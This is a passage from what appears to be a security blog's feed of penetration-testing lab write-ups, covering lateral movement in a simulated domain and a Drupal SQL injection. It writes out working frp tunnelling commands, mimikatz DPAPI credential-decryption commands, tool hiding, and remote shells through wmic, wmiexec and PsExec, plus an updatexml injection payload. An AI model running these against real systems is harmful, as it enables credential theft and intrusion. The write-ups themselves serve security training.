-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1利用frp代理建立二级隧道">1.利用frp代理建立二级隧道</h3><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7d7c51a3ddaf.webp">
-        <img src="/images/security/sec-7d7c51a3ddaf.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 2"
-             
-             loading="lazy" decoding="async" width="1098" height="712"/>
-    </a>
-</div>
-</p>
-<p>4.使用frp隧道远程连接10.0.18.22
-双击打开攻击机2-windows桌面【工具】的【frp】文件夹，在该文件夹空白处，右键弹出菜单，选择【在此处打开命令提示符】。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b3e6193db724.webp">
-        <img src="/images/security/sec-b3e6193db724.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 3"
-             
-             loading="lazy" decoding="async" width="325" height="364"/>
-    </a>
-</div>
-</p>
-<p>在命令提示符窗口中，输入以下命令，开启本地服务端代理监听7000端口。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c frps.ini
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-73f95cc78600.webp">
-        <img src="/images/security/sec-73f95cc78600.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 4"
-             
-             loading="lazy" decoding="async" width="1124" height="128"/>
-    </a>
-</div>
-</p>
-<p>输入以下命令并按下回车，远程连接目标服务器的SSH202.1.10.57服务器，ssh用户名为【test】，密码为【Com.1234】。如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-49c8c4419fac.webp">
-        <img src="/images/security/sec-49c8c4419fac.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 5"
-             
-             loading="lazy" decoding="async" width="568" height="93"/>
-    </a>
-</div>
-</p>
-<p>输入以下命令并按多次回车，执行frpc客户端与服务端连接。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c /tmp/frpc.ini &amp;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-cbde391a68cf.webp">
-        <img src="/images/security/sec-cbde391a68cf.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 6"
-             
-             loading="lazy" decoding="async" width="1121" height="191"/>
-    </a>
-</div>
-</p>
-<p>输入以下命令并按多次回车，在网站门户2中开启frp服务端程序。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c /tmp/frps.ini &amp;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f3f6dabcb638.webp">
-        <img src="/images/security/sec-f3f6dabcb638.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 7"
-             
-             loading="lazy" decoding="async" width="1122" height="154"/>
-    </a>
-</div>
-</p>
-<p>双击打开桌面上的远程桌面，下拉【计算机】，选择【202.1.10.34】，单击【连接】按钮，连接目标202.1.10.34服务器。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b68d441331c2.webp">
-        <img src="/images/security/sec-b68d441331c2.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 8"
-             
-             loading="lazy" decoding="async" width="550" height="373"/>
-    </a>
-</div>
-</p>
-<p>进入远程桌面窗口，关闭服务器管理器窗口，在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f9b6c63f952f.webp">
-        <img src="/images/security/sec-f9b6c63f952f.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 9"
-             
-             loading="lazy" decoding="async" width="198" height="207"/>
-    </a>
-</div>
-</p>
-<p>输入命令并按回车，在网站门户1中开启frp客户端程序。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c frpc.ini
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a5aa4998e6d9.webp">
-        <img src="/images/security/sec-a5aa4998e6d9.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 10"
-             
-             loading="lazy" decoding="async" width="750" height="306"/>
-    </a>
-</div>
-</p>
-<p>依次双击打开桌面上的【工具】→【SocksCap64-4.7】文件夹，并双击打开【SocksCap64.exe】socks代理客户端软件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-55ffc173cb08.webp">
-        <img src="/images/security/sec-55ffc173cb08.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 11"
-             
-             loading="lazy" decoding="async" width="1205" height="624"/>
-    </a>
-</div>
-</p>
-<blockquote>
-<p>注：打开SocksCap64.exe会有些慢。</p>
-</blockquote>
-<p>在socks代理客户端软件窗口中，双击【远程桌面连接*32】图标。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-65cf6acdd773.webp">
-        <img src="/images/security/sec-65cf6acdd773.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 12"
-             
-             loading="lazy" decoding="async" width="1198" height="859"/>
-    </a>
-</div>
-</p>
-<p>弹出远程桌面连接窗口，单击【显示选项】按钮。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-493c5671df5e.webp">
-        <img src="/images/security/sec-493c5671df5e.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 13"
-             
-             loading="lazy" decoding="async" width="546" height="367"/>
-    </a>
-</div>
-</p>
-<p>分别在计算机配置【10.0.18.22:1111】,用户名为【xiaowang@zhida.com】，并勾选【允许我保存凭据】，完成后按回车，进入输入密码窗口。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7618248b10a4.webp">
-        <img src="/images/security/sec-7618248b10a4.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 14"
-             
-             loading="lazy" decoding="async" width="549" height="711"/>
-    </a>
-</div>
-</p>
-<blockquote>
-<p>注：在第八单元的8.2子任务中将LCX添加注册表启动项，由本地3389端口转发本地1111端口，绕过防火墙限制。</p>
-</blockquote>
-<p>弹出密码窗口，输入【Xw@A0107.】并按回车。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e102e2c9f14e.webp">
-        <img src="/images/security/sec-e102e2c9f14e.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 15"
-             
-             loading="lazy" decoding="async" width="523" height="390"/>
-    </a>
-</div>
-</p>
-<p>等待目标远程连接。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-af67cde47f51.webp">
-        <img src="/images/security/sec-af67cde47f51.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 16"
-             
-             loading="lazy" decoding="async" width="563" height="200"/>
-    </a>
-</div>
-</p>
-<p>勾选【不再询问我是否连接到此计算机】，最后单击【是】按钮。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3f4b24d4d2f9.webp">
-        <img src="/images/security/sec-3f4b24d4d2f9.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 17"
-             
-             loading="lazy" decoding="async" width="531" height="600"/>
-    </a>
-</div>
-</p>
-<p>弹出内网10.0.18.22窗口界面，。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-8c727b152d4e.webp">
-        <img src="/images/security/sec-8c727b152d4e.webp"
-             alt="横向渗透：1.利用frp代理建立二级隧道 配图 18"
-             
-             loading="lazy" decoding="async" width="266" height="643"/>
-    </a>
-</div>
-</p>
-<h3 id="2利用mimikatz破解本地rdp保存凭据">2.利用mimikatz破解本地RDP保存凭据</h3><p>单击目标内网机器10.0.18.22的开始菜单按钮。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-48409db26c03.webp">
-        <img src="/images/security/sec-48409db26c03.webp"
-             alt="横向渗透：2.利用mimikatz破解本地RDP保存凭据 配图 19"
-             
-             loading="lazy" decoding="async" width="367" height="321"/>
-    </a>
-</div>
-</p>
-<p>直接输入cmd，弹出【命令提示符】图标，右键【命令提示符】图标并选择【以管理员身份运行】。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-35162d115a9e.webp">
-        <img src="/images/security/sec-35162d115a9e.webp"
-             alt="横向渗透：2.利用mimikatz破解本地RDP保存凭据 配图 20"
-             
-             loading="lazy" decoding="async" width="375" height="645"/>
-    </a>
-</div>
-</p>
-<p>输入以下命令并按回车，查询注册表中的Windows自带的远程桌面登录成功并选择保存凭据时，结果显示为10.0.18.54。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg query &#34;HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Servers&#34;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-948168a18b2a.webp">
-        <img src="/images/security/sec-948168a18b2a.webp"
-             alt="横向渗透：2.利用mimikatz破解本地RDP保存凭据 配图 21"
-             
-             loading="lazy" decoding="async" width="893" height="96"/>
-    </a>
-</div>
-</p>
-<p>输入以下命令并按回车，获取10.0.18.54的Credentials的值，鼠标选中该值并复制。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir /a %userprofile%\AppData\Local\Microsoft\Credentials\*
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>打开桌面上的【此电脑】，在地址栏输入【%userprofile%\AppData】并按回车进入<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录，并将攻击机2-windows桌面【工具】的【mimikatz.exe】、【wmiexec.exe】、【fscan.exe】三个文件复制粘贴到该目录下，如图所示。</p>
-<p>回到命令提示符窗口，输入以下命令按回车进入<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录，并隐藏【mimikatz.exe】、【wmiexec.exe】、【fscan.exe】两个文件。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span><span class="lnt">2
-</span><span class="lnt">3
-</span><span class="lnt">4
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\xiaowang.ZHIDA\AppData
-</span></span><span class="line"><span class="cl">attrib +h  mimikatz.exe
-</span></span><span class="line"><span class="cl">attrib +h  wmiexec.exe
-</span></span><span class="line"><span class="cl">attrib +h  fscan.exe
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并回车，将xxx替换为Credentials的值。利用mimikatz获取Credentials的guidMasterKey值，结果guidMasterKey值为ccedb72c-6f19-48dc-801e-73a88ca0d7c4。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz &#34;dpapi::cred /in:%userprofile%\AppData\Local\Microsoft\Credentials\xxx&#34; exit
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>输入以下命令并回车，使用mimikatz的dpapi模块列出已缓存的主密钥输出为giudMasterKey.txt。如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;privilege::debug&#34; &#34;sekurlsa::dpapi&#34; exit&gt;giudMasterKey.txt
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p>打开giudMasterKey.txt文件，找到ccedb72c-6f19-48dc-801e-73a88ca0d7c4对应MasterKey的值并复制MasterKey的值。</p>
-<p>输入以下命令并回车，替换以下命令yy为Credentials的值，替换以下命令xx为MasterKey的值，结果为得知10.0.18.22的保存凭据的内容，用户名为【xiaozhang@zhida.com】，密码为【abc@321.】。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;dpapi::cred /in:%userprofile%\AppData\Local\Microsoft\Credentials\xx /masterkey:yy&#34; exit
-</span></span></code></pre></td></tr></table>
-</div>
-</div><h3 id="3端口扫描">3.端口扫描</h3><p>输入以下命令并按回车，利用fscan端口扫描工具，扫描目标10.0.18.54，得知135、139、445端口开放。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">fscan -h 10.0.18.54
-</span></span></code></pre></td></tr></table>
-</div>
-</div><h3 id="4wmi横向渗透">4.WMI横向渗透</h3><p>输入以下命令并按回车，利用WMIC执行远程命令，查看目标机上的进程信息。如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">wmic /node:10.0.18.54 /user:xiaozhang@zhida.com /password:abc@321. process list brief
-</span></span></code></pre></td></tr></table>
-</div>
-</div><blockquote>
-<p>注：<code>wmic /node:&lt;目标机IP&gt;/user:&lt;name&gt; /password:&lt;password&gt; process list brief</code></p>
-</blockquote>
-<p>输入以下命令并按回车，使用wmiexec程序连接远程主机，并返回shell，输入whoami回显为当前用户为xiaowang。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">wmiexec zhida.com/xiaozhang:abc@321.@10.0.18.54
-</span></span></code></pre></td></tr></table>
-</div>
-</div><blockquote>
-<p>注：使用WMIC连接远程主机，需要目标主机开放 135 和 445 端口( 135 端⼝是 WMIC 默认的管理端⼝，wimcexec 使⽤445端⼝传回显)。</p>
-</blockquote>
-<h3 id="5psexec工具横向渗透">5.PsExec工具横向渗透</h3><p>攻击机2-windows界面，依次双击打开桌面【工具】→【pstools】文件夹，复制如下图所示。</p>
-<p>复制【PsExec.exe】文件粘贴到门户网站1远程窗口的桌面。</p>
-<p>在桌面shift+右键弹出菜单后，选择【在此打开命令提示符】。</p>
-<p>弹出命令提示符窗口后，输入以下命令并按回车，使用net use命令使门户网站1【202.1.10.34】与内网域主机【10.0.18.54】之间建立ipc$连接。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net use \\10.0.18.54\ipc$ &#34;abc@321.&#34; /user:&#34;xiaozhang@zhida.com&#34;
-</span></span></code></pre></td></tr></table>
-</div>
-</div><blockquote>
-<p>注：创建ipc格式为：【net use \IP\ipc “密码” /user:“账户名” 】。</p>
-</blockquote>
-<p>输入【net use】命令并按回车，查看ipc是否建立成功，结果显示已成功建立ipc。</p>
-<p>输入以下命令并按回车，利用PsExec.exe远程连接10.0.18.54的ipc$，并成功进入【10.0.18.54】的cmd窗口。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">PsExec.exe -accepteula \\10.0.18.54 -s cmd.exe
-</span></span></code></pre></td></tr></table>
-</div>
-</div><blockquote>
-<p>注：以下为参数解释：
--accepteula参数=指定是否自动接受Microsoft软件许可条款。
--s=指定在远程主机上以system账户来运行程序。</p>
-</blockquote>
-<p>分别输入whoami和ipconfig命令并按回车，查看当前用户身份和IP地址，结果显示当前用户为system权限，当前IP地址为10.0.18.54。</p>
-<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用mimikatz工具破解本地用户rdp保存的凭据、fscan工具得知目标主机开放的三个端口，利用wmic和psexec工具可远程进行shell管理，符号实验预期。</p>
-]]></content:encoded>
-    </item>
-    <item>
-      <title>对目标服务器的 Drupal CMS 漏洞进行利用</title>
-      <link>https://yuexuan521.github.io/zh/posts/%E5%AF%B9%E7%9B%AE%E6%A0%87%E6%9C%8D%E5%8A%A1%E5%99%A8%E6%89%80%E5%AD%98%E5%9C%A8drupal-cms%E6%BC%8F%E6%B4%9E%E8%BF%9B%E8%A1%8C%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/</link>
-      <pubDate>Sun, 18 Oct 2026 09:00:00 +0800</pubDate>
-      <guid>https://yuexuan521.github.io/zh/posts/%E5%AF%B9%E7%9B%AE%E6%A0%87%E6%9C%8D%E5%8A%A1%E5%99%A8%E6%89%80%E5%AD%98%E5%9C%A8drupal-cms%E6%BC%8F%E6%B4%9E%E8%BF%9B%E8%A1%8C%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/</guid>
-      <description>理解和掌握如何利用Burp Suite工具构造恶意请求数据包对目标网站进行SQL注入漏洞利用，获取目标网站相关数据库信息。</description>
-      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>理解和掌握如何利用Burp Suite工具构造恶意请求数据包对目标网站进行SQL注入漏洞利用，获取目标网站相关数据库信息。</p>
-<h2 id="知识点">【知识点】</h2><p>Drupal，Burp Suite</p>
-<h2 id="实验原理">【实验原理】</h2><p>Drupal core 7.x-7.32之前的数据库抽象API中的expandArguments函数没有正确构造prepared statement，这使得远程攻击者可以通过包含精心制作的key的数组进行SQL注入攻击。</p>
-<h2 id="软件工具">【软件工具】</h2><ul>
-<li>服务器：Windows Server 2008 1台；防火墙 1台；Windows 10 1台；</li>
-<li>交换机/路由：交换机 2台；路由器 1台；</li>
-<li>软件：火狐浏览器，BurpSuite</li>
-</ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9fca04f36963.webp">
-        <img src="/images/security/sec-9fca04f36963.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
-    </a>
-</div>
-</p>
-<blockquote>
-<p>注：为展现拓扑完整性，拓扑中为实验的拓扑启动的是子任务实验（中灰色部分表示为未启动状态，蓝色部分表示为启动状态）。</p>
-</blockquote>
-<h2 id="实验思路">【实验思路】</h2><ol>
-<li>访问目标网站并配置代理服务；</li>
-<li>用户登录请求数据包抓取；</li>
-<li>构造恶意请求数据包，获取目标网站数据库相关信息。</li>
-</ol>
-<h2 id="实验预期">【实验预期】</h2><p>能够利用Burp Suite工具构造恶意请求数据包，对目标网站SQL注入漏洞进行利用，获取目标网站数据库名称、数据表名称、字段名称和详细数据等相关信息。</p>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1访问目标网站并配置代理服务">1.访问目标网站并配置代理服务</h3><p>登录实验拓扑图左下角的【攻击机2-Windows】，选择并打开虚拟机桌面的火狐浏览器，在浏览器的地址栏中输入URL地址：<code>http://202.1.10.34:8080</code>并按回车键，页面显示网站的主页，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ec231376a3cb.webp">
-        <img src="/images/security/sec-ec231376a3cb.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 2"
-             
-             loading="lazy" decoding="async" width="1440" height="866"/>
-    </a>
-</div>
-</p>
-<p>单击火狐浏览器右上角【三】图标，弹出菜单栏，单击选择【选项】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a48c18273a66.webp">
-        <img src="/images/security/sec-a48c18273a66.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 3"
-             
-             loading="lazy" decoding="async" width="462" height="1099"/>
-    </a>
-</div>
-</p>
-<p>依次单击【常规】→网络设置的【设置】按钮，进入火狐浏览器代理窗口，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-214557d016d5.webp">
-        <img src="/images/security/sec-214557d016d5.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 4"
-             
-             loading="lazy" decoding="async" width="1440" height="921"/>
-    </a>
-</div>
-</p>
-<p>单击【手动配置代理】单选按钮，并单击【确定】按钮，完成浏览器代理服务配置，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-28c3c829dfe7.webp">
-        <img src="/images/security/sec-28c3c829dfe7.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 5"
-             
-             loading="lazy" decoding="async" width="1325" height="934"/>
-    </a>
-</div>
-</p>
-<p>双击桌面上的【BurpSuiteCommunity.exe】图标，打开Burp Suite工具，弹出窗口依次单击【Delete】→【Next】→【Start Burp】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9c9377f06cb4.webp">
-        <img src="/images/security/sec-9c9377f06cb4.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 6"
-             
-             loading="lazy" decoding="async" width="824" height="626"/>
-    </a>
-</div>
-
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f657edcef315.webp">
-        <img src="/images/security/sec-f657edcef315.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 7"
-             
-             loading="lazy" decoding="async" width="1438" height="952"/>
-    </a>
-</div>
-
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0a66ebd8c387.webp">
-        <img src="/images/security/sec-0a66ebd8c387.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 8"
-             
-             loading="lazy" decoding="async" width="1440" height="952"/>
-    </a>
-</div>
-</p>
-<p>弹出Burp Suite工具窗口后，单击【Proxy】选项卡，并单击【Options】选项卡，查看Burp Suite工具代理配置是否与火狐浏览器代理服务配置一致，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3da6c0d36504.webp">
-        <img src="/images/security/sec-3da6c0d36504.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 9"
-             
-             loading="lazy" decoding="async" width="1440" height="489"/>
-    </a>
-</div>
-</p>
-<h3 id="2用户登录请求数据包抓取">2.用户登录请求数据包抓取</h3><p>单击【Intercept】选项卡，并单击【Intercept is off】按钮，将【Interccept is off】按钮状态修改为【Interccept is on】状态按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6582fa5dd746.webp">
-        <img src="/images/security/sec-6582fa5dd746.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 10"
-             
-             loading="lazy" decoding="async" width="1041" height="266"/>
-    </a>
-</div>
-</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-23e813144bcf.webp">
-        <img src="/images/security/sec-23e813144bcf.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 11"
-             
-             loading="lazy" decoding="async" width="1417" height="265"/>
-    </a>
-</div>
-</p>
-<p>回到在浏览器页面在Username中填写用户名为“admin”，填写Password内容为“admin”，并按【Login】按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-54bc5940e32c.webp">
-        <img src="/images/security/sec-54bc5940e32c.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 12"
-             
-             loading="lazy" decoding="async" width="672" height="1003"/>
-    </a>
-</div>
-</p>
-<p>返回Burp Sutie工具，发现登录请求数据包已被成功抓取，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-37627f7e9062.webp">
-        <img src="/images/security/sec-37627f7e9062.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 13"
-             
-             loading="lazy" decoding="async" width="1440" height="621"/>
-    </a>
-</div>
-</p>
-<p>为了能够多次构造恶意请求数据包，可以将数据包发送至Repeater模块。在数据包内容窗口中，右键单击空白处，在所弹出的快捷菜单中选择【Send to Repeater】选项，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-24ac20292f3f.webp">
-        <img src="/images/security/sec-24ac20292f3f.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 14"
-             
-             loading="lazy" decoding="async" width="1440" height="550"/>
-    </a>
-</div>
-</p>
-<h3 id="3构造恶意请求数据包获取目标网站数据库相关信息">3.构造恶意请求数据包，获取目标网站数据库相关信息</h3><p>首先左侧的第15行代码的【Log+in】结尾处加POC以下语句,并单击【Send】按钮，如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,(database())),0)%23]=bob&amp;name[0]=a
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-aab5ae3ae132.webp">
-        <img src="/images/security/sec-aab5ae3ae132.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 15"
-             
-             loading="lazy" decoding="async" width="850" height="958"/>
-    </a>
-</div>
-</p>
-<p>单击在右侧【Response】下方的【Raw】，找到第74行代码，其中database()函数会查询当前网站服务所使用的数据库名称。目标响应后，可发现右侧回显结果后半部分爆出数据库Drupal，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d49c1ed79f0d.webp">
-        <img src="/images/security/sec-d49c1ed79f0d.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 16"
-             
-             loading="lazy" decoding="async" width="1440" height="834"/>
-    </a>
-</div>
-</p>
-<p>在左侧的第15行代码的【Log+in】结尾处修改POC为以下语句,并单击【Send】按钮，如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
